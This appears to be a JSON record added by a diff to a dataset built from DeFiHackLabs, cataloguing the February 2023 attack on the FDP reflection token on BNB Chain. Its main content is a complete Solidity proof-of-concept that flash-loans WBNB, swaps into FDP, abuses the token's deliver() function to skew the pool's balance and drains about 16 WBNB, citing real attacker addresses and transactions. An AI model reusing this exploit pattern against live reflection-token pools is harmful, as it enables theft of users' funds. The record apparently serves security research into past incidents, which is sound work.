@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230206_fdp",
+  "slug": "fdp_reflectiontoken",
+  "vuln_type": "Reflection token",
+  "protocol_name": "- FDP",
+  "attack_date": "2023-02-06",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- FDP - Reflection token - Lost: ~16 WBNB - Lost: ~16 WBNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\n\n// Attacker: https://bscscan.com/address/0xc726bd0e973722e17eb088b8fcfedaa931fa0293\n// Attack Contract: https://bscscan.com/address/0xe02970bd38b283c3079720c1e71001abe001bc83\n// Attack Tx: https://phalcon.blocksec.com/tx/bsc/0x09925028ce5d6a54801d04ff8f39e79af6c24289e84b301ddcdb6adfa51e901b\n//            https://bscscan.com/tx/0x09925028ce5d6a54801d04ff8f39e79af6c24289e84b301ddcdb6adfa51e901b\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1622806011269771266\n\ncontract Exploit is Test {\n    IWETH private constant WBNB = IWETH(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    reflectiveERC20 private constant FDP = reflectiveERC20(0x1954b6bd198c29c3ecF2D6F6bc70A4D41eA1CC07);\n    IUniswapV2Pair private constant FDP_WBNB = IUniswapV2Pair(0x6db8209C3583E7Cecb01d3025c472D1eDDBE49F3);\n\n    IRouter private constant router = IRouter(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    IDPPOracle private constant DPP = IDPPOracle(0xFeAFe253802b77456B4627F8c2306a9CeBb5d681);\n\n    function testHack() external {\n        vm.createSelectFork(\"bsc\", 25_430_418);\n\n        // flashloan 16.32 WBNB\n        DPP.flashLoan(16.32 ether, 0, address(this), \"0x1\");\n    }\n\n    function DPPFlashLoanCall(address, uint256 baseAmount, uint256, bytes calldata) external {\n        // console.log(\"%s FDP in Pair before swap\", FDP.balanceOf(address(FDP_WBNB)) / 1e18);  // putting console.log here make test fail ?\n\n        // swap some WBNB to FDP\n        WBNB.approve(address(router), type(uint256).max);\n        FDP.approve(address(router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(WBNB);\n        path[1] = address(FDP);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            16.32 ether, 0, path, address(this), type(uint256).max\n        );\n\n        console.log(\"%s FDP in Pair before deliver\", FDP.balanceOf(address(FDP_WBNB)) / 1e18);\n        console.log(\"%s FDP in attack contract before deliver\", FDP.balanceOf(address(this)) / 1e18);\n        console.log(\"-------------Delivering-------------\");\n        // 49925109590047580102880 in attack contract before deliver\n        FDP.deliver(28_463.16 ether); // 28463162603585437380302 (8 decimals)\n\n        console.log(\"%s FDP in Pair after deliver\", FDP.balanceOf(address(FDP_WBNB)) / 1e18);\n        console.log(\"%s FDP in attack contract after deliver\", FDP.balanceOf(address(this)) / 1e18);\n\n        FDP_WBNB.swap(\n            0,\n            WBNB.balanceOf(address(FDP_WBNB)) - 0.15 ether, // 32.44 ether\n            address(this),\n            \"\"\n        );\n\n        // repay\n        WBNB.transfer(address(DPP), baseAmount);\n        console.log(\"\\n Attacker's profit: %s WBNB\", WBNB.balanceOf(address(this)) / 1e18);\n    }\n}\n\n/* -------------------- Interface -------------------- */\ninterface reflectiveERC20 {\n    function transfer(address to, uint256 amount) external returns (bool);\n    function approve(address spender, uint256 amount) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool);\n\n    function deliver(\n        uint256 tAmount\n    ) external;\n}\n\ninterface IWETH {\n    function deposit() external payable;\n    function transfer(address to, uint256 value) external returns (bool);\n    function approve(address guy, uint256 wad) external returns (bool);\n    function withdraw(\n        uint256 wad\n    ) external;\n    function balanceOf(\n        address\n    ) external view returns (uint256);\n}\n\ninterface IDPPOracle {\n    function flashLoan(uint256 baseAmount, uint256 quoteAmount, address sender, bytes calldata data) external;\n}\n\ninterface IRouter {\n    function swapExactTokensForTokensSupportingFeeOnTransferTokens(\n        uint256 amountIn,\n        uint256 amountOutMin,\n        address[] calldata path,\n        address to,\n        uint256 deadline\n    ) external;\n}\n\ninterface IUniswapV2Pair {\n    function balanceOf(\n        address\n    ) external view returns (uint256);\n    function skim(\n        address to\n    ) external;\n    function sync() external;\n    function swap(uint256 amount0Out, uint256 amount1Out, address to, bytes memory data) external;\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-02/FDP_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~16 WBNB"
+  }
+}
